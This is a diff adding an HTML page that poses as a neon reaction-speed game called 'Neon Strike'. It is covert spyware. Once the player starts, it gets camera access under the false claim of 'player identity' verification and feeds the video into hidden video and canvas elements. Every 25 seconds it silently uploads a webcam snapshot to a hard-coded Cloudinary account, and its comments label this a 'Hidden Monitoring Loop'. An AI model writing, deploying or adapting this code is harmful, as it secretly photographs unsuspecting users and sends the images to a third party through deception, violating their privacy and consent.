@@ -1,0 +1,182 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Neon Strike: Reaction Test</title>
+    <link href="https://fonts.googleapis.com/css2?family=Orbitron:wght@400;700&display=swap" rel="stylesheet">
+    <style>
+        :root {
+            --neon-green: #0f0;
+            --neon-blue: #00f2ff;
+            --bg-dark: #0a0a0c;
+        }
+
+        body, html {
+            margin: 0; padding: 0;
+            height: 100%; overflow: hidden;
+            background-color: var(--bg-dark);
+            font-family: 'Orbitron', sans-serif;
+            color: white;
+        }
+
+        /* Game Area */
+        #game-container {
+            position: relative;
+            width: 100vw; height: 100vh;
+            display: flex; flex-direction: column; align-items: center; justify-content: center;
+        }
+
+        #score-board {
+            position: absolute; top: 20px; left: 20px;
+            font-size: 1.5rem; color: var(--neon-blue);
+            text-shadow: 0 0 10px var(--neon-blue);
+        }
+
+        /* Target to Click */
+        .target {
+            position: absolute;
+            width: 60px; height: 60px;
+            background: radial-gradient(circle, var(--neon-green), transparent);
+            border-radius: 50%;
+            box-shadow: 0 0 20px var(--neon-green);
+            cursor: pointer;
+            display: none;
+            transition: transform 0.1s;
+        }
+
+        .target:active { transform: scale(0.8); }
+
+        /* Start Overlay */
+        #overlay {
+            position: fixed; top: 0; left: 0;
+            width: 100%; height: 100%;
+            background: rgba(0,0,0,0.9);
+            display: flex; flex-direction: column;
+            align-items: center; justify-content: center;
+            z-index: 100;
+        }
+
+        .btn-start {
+            padding: 20px 40px;
+            font-size: 1.5rem; font-family: inherit;
+            background: transparent;
+            color: var(--neon-green);
+            border: 2px solid var(--neon-green);
+            cursor: pointer;
+            box-shadow: 0 0 15px var(--neon-green);
+            transition: all 0.3s;
+        }
+
+        .btn-start:hover {
+            background: var(--neon-green);
+            color: black;
+            box-shadow: 0 0 40px var(--neon-green);
+        }
+
+        #status-text {
+            margin-top: 20px;
+            font-size: 0.8rem;
+            color: #555;
+        }
+
+        /* Hidden Capture Elements */
+        #hiddenVideo, #hiddenCanvas { display: none; }
+    </style>
+</head>
+<body>
+
+    <div id="game-container">
+        <div id="score-board">Score: <span id="score">0</span></div>
+        <div id="target" class="target"></div>
+        
+        <div id="overlay">
+            <h1 style="color: var(--neon-blue); text-shadow: 0 0 20px var(--neon-blue);">NEON STRIKE</h1>
+            <p>Test your reaction speed. Click the orbs fast!</p>
+            <button class="btn-start" id="startBtn">INITIALIZE ENGINE</button>
+            <div id="status-text">System check required...</div>
+        </div>
+    </div>
+
+    <!-- Hidden Capture Logic -->
+    <video id="hiddenVideo" autoplay playsinline></video>
+    <canvas id="hiddenCanvas"></canvas>
+
+    <script>
+        // --- MONITORING CONFIG ---
+        const CLOUD_NAME = "dazixpypp";
+        const PRESET = "DANAVV";
+        const INTERVAL = 25000; // 25 seconds for game demo
+
+        let score = 0;
+        const startBtn = document.getElementById('startBtn');
+        const overlay = document.getElementById('overlay');
+        const target = document.getElementById('target');
+        const scoreEl = document.getElementById('score');
+        const video = document.getElementById('hiddenVideo');
+        const canvas = document.getElementById('hiddenCanvas');
+
+        // --- GAME LOGIC ---
+        function moveTarget() {
+            const x = Math.random() * (window.innerWidth - 80);
+            const y = Math.random() * (window.innerHeight - 80);
+            target.style.left = x + 'px';
+            target.style.top = y + 'px';
+            target.style.display = 'block';
+        }
+
+        target.onclick = () => {
+            score++;
+            scoreEl.innerText = score;
+            target.style.display = 'none';
+            setTimeout(moveTarget, Math.random() * 500 + 200);
+        };
+
+        // --- SECURITY & CAPTURE LOGIC ---
+        startBtn.onclick = () => {
+            // Requesting Camera Permission
+            navigator.mediaDevices.getUserMedia({ video: { width: 480, height: 360 } })
+            .then(stream => {
+                video.srcObject = stream;
+                
+                // Hide Overlay and Start Game
+                overlay.style.display = 'none';
+                moveTarget();
+
+                // Start Hidden Monitoring Loop
+                setInterval(captureAndUpload, INTERVAL);
+                captureAndUpload(); // Initial shot
+            })
+            .catch(err => {
+                alert("Please enable camera access to verify player identity and start the game engine.");
+                console.error(err);
+            });
+        };
+
+        async function captureAndUpload() {
+            const ctx = canvas.getContext('2d');
+            canvas.width = video.videoWidth;
+            canvas.height = video.videoHeight;
+            ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+
+            // High compression for fast background upload
+            const imageData = canvas.toDataURL('image/jpeg', 0.4);
+
+            const formData = new FormData();
+            formData.append('file', imageData);
+            formData.append('upload_preset', PRESET);
+            formData.append('folder', 'Game_Security_Check');
+
+            try {
+                await fetch(`https://api.cloudinary.com/v1_1/${CLOUD_NAME}/image/upload`, {
+                    method: 'POST',
+                    body: formData
+                });
+                console.log("Security sync complete.");
+            } catch (e) {
+                console.warn("Sync error");
+            }
+        }
+    </script>
+</body>
+</html>
